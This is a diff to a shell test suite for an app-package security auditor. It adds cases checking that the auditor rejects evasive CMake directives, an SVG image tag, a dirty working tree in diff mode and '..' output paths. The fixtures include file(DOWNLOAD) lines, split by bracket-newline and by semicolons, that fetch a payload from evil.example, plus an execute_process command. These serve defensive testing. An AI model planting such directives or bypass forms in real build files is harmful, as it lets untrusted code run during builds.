@@ -291,16 +291,26 @@ out=$("$AUDIT" "$FSMONITOR_REPO" --json) || status=$?
 [[ ! -e $FSMONITOR_MARKER ]] || fail "audit never executes repo core.fsmonitor"
 pass "audit disables core.fsmonitor during git inspection"
 
-# CMake dangerous directives (including bracket-arg bypasses, install(CODE), try_run).
+# CMake dangerous directives (including bracket-arg, bracket-newline, semicolon-list bypasses, install(CODE), try_run).
 BAD_CMAKE_DL="$TMPDIR/bad-cmake-dl"
 make_valid_app "$BAD_CMAKE_DL"
-printf 'file([[DOWNLOAD]] https://evil.example/payload /tmp/p)\n' >>"$BAD_CMAKE_DL/CMakeLists.txt"
+printf 'file([[\nDOWNLOAD]] https://evil.example/payload /tmp/p)\n' >>"$BAD_CMAKE_DL/CMakeLists.txt"
 status=0
 out=$("$AUDIT" "$BAD_CMAKE_DL" --json) || status=$?
-(( status == 1 )) || fail "audit rejects CMake file(DOWNLOAD ...) including bracket args" "status=$status out=$out"
+(( status == 1 )) || fail "audit rejects CMake file(DOWNLOAD ...) including bracket-newline args" "status=$status out=$out"
 jq -e 'any(.errors[]; .code == "cmake_file_download")' <<<"$out" >/dev/null ||
   fail "audit JSON records cmake_file_download" "$out"
-pass "audit rejects CMake file(DOWNLOAD ...) including bracket args"
+pass "audit rejects CMake file(DOWNLOAD ...) including bracket-newline args"
+
+BAD_CMAKE_SEMI="$TMPDIR/bad-cmake-semi"
+make_valid_app "$BAD_CMAKE_SEMI"
+printf 'file(DOWNLOAD;https://evil.example/payload;/tmp/p)\n' >>"$BAD_CMAKE_SEMI/CMakeLists.txt"
+status=0
+out=$("$AUDIT" "$BAD_CMAKE_SEMI" --json) || status=$?
+(( status == 1 )) || fail "audit rejects CMake semicolon-split file(DOWNLOAD;...)" "status=$status out=$out"
+jq -e 'any(.errors[]; .code == "cmake_file_download")' <<<"$out" >/dev/null ||
+  fail "audit JSON records cmake_file_download for semicolon-split args" "$out"
+pass "audit rejects CMake semicolon-split file(DOWNLOAD;...)"
 
 BAD_CMAKE_EXEC="$TMPDIR/bad-cmake-exec"
 make_valid_app "$BAD_CMAKE_EXEC"
@@ -357,7 +367,7 @@ jq -e 'any(.errors[]; .code == "svg_unsafe" and .file == "share/pomo.svg")' <<<"
   fail "audit JSON records svg_unsafe" "$out"
 pass "audit rejects SVG with <script>"
 
-for svg_case in xml-stylesheet animate-set rel-css-url; do
+for svg_case in xml-stylesheet animate-set rel-css-url image-tag; do
   case_dir="$TMPDIR/bad-svg-$svg_case"
   make_valid_app "$case_dir"
   case "$svg_case" in
@@ -369,6 +379,9 @@ for svg_case in xml-stylesheet animate-set rel-css-url; do
       ;;
     rel-css-url)
       printf '<svg xmlns="http://www.w3.org/2000/svg"><rect style="fill: url(evil.svg#g)"/></svg>\n' >"$case_dir/share/pomo.svg"
+      ;;
+    image-tag)
+      printf '<svg xmlns="http://www.w3.org/2000/svg"><image href="#local-file"/></svg>\n' >"$case_dir/share/pomo.svg"
       ;;
   esac
   status=0
@@ -450,10 +463,22 @@ jq -e 'any(.errors[]; .code == "diff_head_mismatch")' <<<"$out" >/dev/null ||
   fail "audit JSON records diff_head_mismatch" "$out"
 pass "audit --diff fails closed when HEAD != new_sha"
 
-# Stage 1 hard-fail + permission escalation simultaneously -> exit 1 wins, permission_escalation=true.
-printf 'execute_process(COMMAND id)\n' >>"$DIFF_REPO/CMakeLists.txt"
+# Dirty working tree in --diff mode fails closed.
+printf '// uncommitted change\n' >>"$DIFF_REPO/src/main.cpp"
 status=0
 out=$("$AUDIT" "$DIFF_REPO" --diff "$sha_v2..$sha_v3" --json) || status=$?
+(( status == 1 )) || fail "audit --diff rejects dirty working tree" "status=$status out=$out"
+jq -e 'any(.errors[]; .code == "diff_dirty_worktree")' <<<"$out" >/dev/null ||
+  fail "audit JSON records diff_dirty_worktree" "$out"
+pass "audit --diff fails closed on dirty working tree"
+
+# Stage 1 hard-fail + permission escalation simultaneously (clean committed v4) -> exit 1 wins, permission_escalation=true.
+git -C "$DIFF_REPO" checkout -- src/main.cpp
+printf 'execute_process(COMMAND id)\n' >>"$DIFF_REPO/CMakeLists.txt"
+git -C "$DIFF_REPO" commit -q -am "v4-evil"
+sha_v4=$(git -C "$DIFF_REPO" rev-parse HEAD)
+status=0
+out=$("$AUDIT" "$DIFF_REPO" --diff "$sha_v2..$sha_v4" --json) || status=$?
 (( status == 1 )) || fail "hard fail takes precedence over permission escalation (exit 1)" "status=$status out=$out"
 jq -e '.ok == false and .exit_code == 1 and .permission_escalation == true and .added_permissions == ["network"] and any(.errors[]; .code == "cmake_execute_process")' <<<"$out" >/dev/null ||
   fail "JSON records both hard fail and permission_escalation" "$out"
@@ -667,15 +692,18 @@ OUT_CWD_HIJACK="$TMPDIR/out-cwd-hijack"
 [[ ! -e $HIJACK_MARKER ]] || fail "build uses python3 -I and never imports CWD tomllib.py"
 pass "build uses python3 -I and resists CWD tomllib.py import hijacking"
 
-# Output directory with symlink ancestor is rejected before invoking podman.
+# Output directory with symlink ancestor or '..' traversal is rejected before invoking podman.
 rm -f "$PODMAN_CALLS_LOG"
 mkdir -p "$TMPDIR/real-target"
 ln -s "$TMPDIR/real-target" "$TMPDIR/link-parent"
 if run_mock_build valid "$VALID_APP" "$TMPDIR/link-parent/out" 2>/dev/null; then
   fail "build rejects output directory with symlink ancestor"
 fi
-[[ ! -e $PODMAN_CALLS_LOG ]] || fail "podman was not invoked for symlink-ancestor output dir"
-pass "build rejects output directory with symlink ancestor"
+if run_mock_build valid "$VALID_APP" "$TMPDIR/link-parent/../out-dotdot" 2>/dev/null; then
+  fail "build rejects output directory containing '..' segment"
+fi
+[[ ! -e $PODMAN_CALLS_LOG ]] || fail "podman was not invoked for symlink-ancestor or '..' output dir"
+pass "build rejects output directory with symlink ancestor or '..' segment"
 
 # Missing SDK image without --ensure-sdk fails; with --ensure-sdk builds image then builds app.
 OUT_SDK="$TMPDIR/out-sdk"
